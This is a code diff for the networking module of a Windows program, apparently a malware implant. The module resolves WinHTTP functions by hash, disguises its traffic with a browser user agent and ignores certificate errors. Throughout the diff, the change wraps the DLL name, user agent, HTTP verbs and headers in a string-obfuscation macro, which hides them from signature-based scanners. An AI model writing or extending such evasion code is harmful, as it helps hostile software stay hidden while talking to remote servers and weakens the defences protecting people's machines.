@@ -4,6 +4,7 @@
 #include "network.h"
 #include "crt/Mystring.h"
 #include "api_resolver/resolver.h"
+#include "Utils/obfuscate.h"
 #include <stdio.h>
 #ifndef SECURITY_FLAG_IGNORE_UNKNOWN_CA
 #define SECURITY_FLAG_IGNORE_UNKNOWN_CA        0x00000100
@@ -36,7 +37,7 @@ static PVOID EnsureModuleLoaded(DWORD moduleHash) {
         (pLoadLibraryW)GetExportByHash(k32, H_LOADLIBRARYW);
     if (!MyLoadLibraryW) return nullptr;
 
-    return (PVOID)MyLoadLibraryW(L"winhttp.dll");
+    return (PVOID)MyLoadLibraryW(AY_OBFUSCATE(L"winhttp.dll"));
 }
 
 MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
@@ -66,9 +67,7 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
         !MyWinHttpReadData || !MyWinHttpCloseHandle || !MyWinHttpSetOption)
         return response;
 
-    const wchar_t* s_ua = L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-                          L"AppleWebKit/537.36 (KHTML, like Gecko) "
-                          L"Chrome/120.0.0.0 Safari/537.36";
+    const wchar_t* s_ua = AY_OBFUSCATE(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36");
 
     HINTERNET session = MyWinHttpOpen(
         s_ua,
@@ -89,7 +88,7 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
     HINTERNET connect = MyWinHttpConnect(session, HOST, port, 0);
     if (!connect) { MyWinHttpCloseHandle(session); return response; }
 
-    const wchar_t* s_post = L"POST";
+    const wchar_t* s_post = AY_OBFUSCATE(L"POST");
 
     HINTERNET request = MyWinHttpOpenRequest(
         connect, s_post, path, nullptr,
@@ -110,7 +109,7 @@ MyString HttpPost(const wchar_t* HOST, const wchar_t* path,
         MyWinHttpSetOption(request, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
     }
 
-    const wchar_t* headers = L"Content-Type: text/html\r\n";
+    const wchar_t* headers = AY_OBFUSCATE(L"Content-Type: text/html\r\n");
 
     BOOL sent = MyWinHttpSendRequest(
         request, headers, (DWORD)-1L,
@@ -173,9 +172,7 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
         !MyWinHttpReadData || !MyWinHttpCloseHandle || !MyWinHttpSetOption)
         return response;
 
-    const wchar_t* s_ua = L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-                          L"AppleWebKit/537.36 (KHTML, like Gecko) "
-                          L"Chrome/120.0.0.0 Safari/537.36";
+    const wchar_t* s_ua = AY_OBFUSCATE(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36");
 
     HINTERNET session = MyWinHttpOpen(
         s_ua,
@@ -196,7 +193,7 @@ MyString HttpGet(const wchar_t* HOST, const wchar_t* path,
     HINTERNET connect = MyWinHttpConnect(session, HOST, port, 0);
     if (!connect) { MyWinHttpCloseHandle(session); return response; }
 
-    const wchar_t* s_get = L"GET";
+    const wchar_t* s_get = AY_OBFUSCATE(L"GET");
 
     HINTERNET request = MyWinHttpOpenRequest(
         connect, s_get, path, nullptr,
